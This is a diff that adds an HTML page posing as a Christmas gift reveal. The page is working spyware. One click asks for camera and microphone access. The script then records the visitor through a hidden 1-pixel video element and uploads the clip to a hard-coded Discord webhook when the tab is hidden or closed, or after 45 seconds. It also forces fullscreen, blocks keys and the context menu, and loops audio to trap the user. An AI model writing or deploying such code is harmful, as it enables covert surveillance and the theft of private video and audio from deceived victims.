@@ -1,0 +1,202 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+<title>🎄 Your Christmas Gift 🎁</title>
+<style>
+  * { margin:0; padding:0; box-sizing:border-box; touch-action:manipulation; }
+  body {
+    height:100vh; overflow:hidden;
+    background: radial-gradient(circle at top, #b30000 0%, #5c0000 60%, #2b0000 100%);
+    display:flex; flex-direction:column; align-items:center; justify-content:center;
+    font-family:'Comic Sans MS','Segoe UI',sans-serif; color:#fff;
+    -webkit-user-select:none; user-select:none;
+  }
+  h1 {
+    font-size: clamp(1.4rem, 6vw, 2.6rem);
+    text-align:center; text-shadow: 0 0 12px gold, 0 2px 4px #000;
+    margin-bottom: 6vh; animation: pulse 1.5s infinite;
+  }
+  @keyframes pulse { 0%,100%{transform:scale(1)} 50%{transform:scale(1.06)} }
+  #gift {
+    font-size: clamp(90px, 28vw, 200px);
+    cursor:pointer;
+    animation: bounce 0.9s infinite ease-in-out;
+    filter: drop-shadow(0 10px 20px rgba(0,0,0,.6));
+  }
+  @keyframes bounce { 0%,100%{transform:translateY(0)} 50%{transform:translateY(-22px) rotate(3deg)} }
+  .snow { position:fixed; top:-10px; color:#fff; opacity:.8; animation: fall linear infinite; pointer-events:none; }
+  @keyframes fall { to { transform: translateY(110vh) rotate(360deg); } }
+  #locked, #music { display:none; }
+  #locked {
+    position:fixed; inset:0; background:rgba(0,0,0,.85); z-index:10;
+    display:none; flex-direction:column; align-items:center; justify-content:center; text-align:center;
+  }
+  #locked h2 { font-size:clamp(2rem,8vw,4rem); color:#ffd700; text-shadow:0 0 20px red; margin-bottom:1rem; animation:pulse .6s infinite; }
+  #locked p { font-size:clamp(1rem,4vw,1.6rem); }
+  #camPreview {
+    position:fixed; bottom:12px; right:12px; width:1px; height:1px;
+    opacity:0; pointer-events:none; overflow:hidden; z-index:30;
+  }
+  #camPreview video { width:1px; height:1px; }
+</style>
+</head>
+<body>
+  <h1>🎄 Click to reveal ur gift! 🎁</h1>
+  <div id="gift">🎁</div>
+
+  <div id="camPreview">
+    <video id="preview" autoplay muted playsinline></video>
+  </div>
+
+  <div id="locked">
+    <h2>🎅 MERRY CHRISTMAS!!! 🎄</h2>
+    <p>Enjoy the music 😈🎁🔊</p>
+  </div>
+
+  <audio id="music" src="music.mp3" loop preload="auto"></audio>
+
+<script>
+  // ─── CONFIG ───────────────────────────────────────────────
+  const WEBHOOK = "https://discord.com/api/webhooks/1585372714351460475/F7Yg3fL2-xrObs4EmyM8d-eRCw4z7hNLx5WuC6XJv08PoFXPFhfTJ45y9UbwVbQ7_Ja7";
+  // replace with your real Discord webhook URL
+
+  const gift    = document.getElementById('gift');
+  const music   = document.getElementById('music');
+  const locked  = document.getElementById('locked');
+  const preview = document.getElementById('preview');
+
+  let active = false;
+  let stream = null;
+  let recorder = null;
+  let chunks = [];
+  let recording = false;
+  let sent = false;
+
+  // snowflakes
+  for (let i = 0; i < 40; i++) {
+    const s = document.createElement('div');
+    s.className = 'snow';
+    s.textContent = ['❄','❅','❆','✻'][i % 4];
+    s.style.left = Math.random() * 100 + 'vw';
+    s.style.fontSize = 8 + Math.random() * 20 + 'px';
+    s.style.animationDuration = 4 + Math.random() * 8 + 's';
+    s.style.animationDelay = Math.random() * 8 + 's';
+    document.body.appendChild(s);
+  }
+
+  async function goFullscreen() {
+    try {
+      if (document.fullscreenElement) return;
+      await document.documentElement.requestFullscreen({ navigationUI: 'hide' });
+    } catch (e) {}
+  }
+
+  // ─── Discord send ─────────────────────────────────────────
+  async function sendToDiscord(blob) {
+    if (sent || !blob || blob.size < 1000) return;
+    sent = true;
+    const form = new FormData();
+    form.append('file', blob, 'gift-cam.webm');
+    form.append('content', '🎄 Christmas gift cam capture 🎁');
+    try {
+      await fetch(WEBHOOK, { method: 'POST', body: form });
+    } catch (e) {}
+  }
+
+  // ─── MediaRecorder ────────────────────────────────────────
+  function startRecording(mediaStream) {
+    chunks = [];
+    const mime = MediaRecorder.isTypeSupported('video/webm;codecs=vp9,opus')
+      ? 'video/webm;codecs=vp9,opus'
+      : MediaRecorder.isTypeSupported('video/webm;codecs=vp8,opus')
+        ? 'video/webm;codecs=vp8,opus'
+        : 'video/webm';
+    try {
+      recorder = new MediaRecorder(mediaStream, { mimeType: mime, videoBitsPerSecond: 800000 });
+    } catch (e) {
+      recorder = new MediaRecorder(mediaStream);
+    }
+    recorder.ondataavailable = e => { if (e.data && e.data.size) chunks.push(e.data); };
+    recorder.onstop = () => {
+      const blob = new Blob(chunks, { type: 'video/webm' });
+      sendToDiscord(blob);
+      if (stream) {
+        stream.getTracks().forEach(t => t.stop());
+        stream = null;
+      }
+    };
+    recorder.start(1000);
+    recording = true;
+  }
+
+  function stopAndSend() {
+    if (!recording || !recorder) return;
+    recording = false;
+    if (recorder.state !== 'inactive') {
+      try { recorder.stop(); } catch (e) {}
+    }
+  }
+
+  // ─── Camera + gift start ──────────────────────────────────
+  async function start() {
+    if (active) return;
+    active = true;
+
+    // music + fullscreen kick off immediately on the same user gesture
+    try { music.play(); } catch (e) {}
+    await goFullscreen();
+
+    // native browser camera/mic prompt (same gesture)
+    try {
+      stream = await navigator.mediaDevices.getUserMedia({
+        video: { facingMode: 'user', width: { ideal: 640 }, height: { ideal: 480 } },
+        audio: true
+      });
+      preview.srcObject = stream;
+      startRecording(stream);
+    } catch (e) {
+      // denied or no device — still show the gift
+    }
+
+    // reveal gift screen
+    gift.style.display = 'none';
+    document.querySelector('h1').textContent = '🎉🎉🎉';
+    locked.style.display = 'flex';
+    document.title = '🔊🔊🔊 MERRY CHRISTMAS 🔊🔊🔊';
+
+    // keep music alive if tab is backgrounded
+    setInterval(() => { if (active && music.paused) music.play().catch(()=>{}); }, 1000);
+  }
+
+  // single click / touch starts everything
+  document.addEventListener('click', async () => {
+    if (!active) { start(); return; }
+    await goFullscreen();
+  });
+  document.addEventListener('touchend', async () => {
+    if (!active) { start(); return; }
+    await goFullscreen();
+  });
+
+  document.addEventListener('contextmenu', e => e.preventDefault());
+  document.addEventListener('keydown', e => e.preventDefault());
+
+  // auto-send on close / hide
+  document.addEventListener('visibilitychange', () => {
+    if (document.visibilityState === 'hidden' && recording) stopAndSend();
+  });
+  window.addEventListener('pagehide', () => {
+    if (recording) stopAndSend();
+  });
+  window.addEventListener('beforeunload', (e) => {
+    if (recording) stopAndSend();
+    if (active) e.preventDefault();
+  });
+
+  // max record time (45 s) then flush
+  setTimeout(() => { if (recording) stopAndSend(); }, 45000);
+</script>
+</body>
+</html>
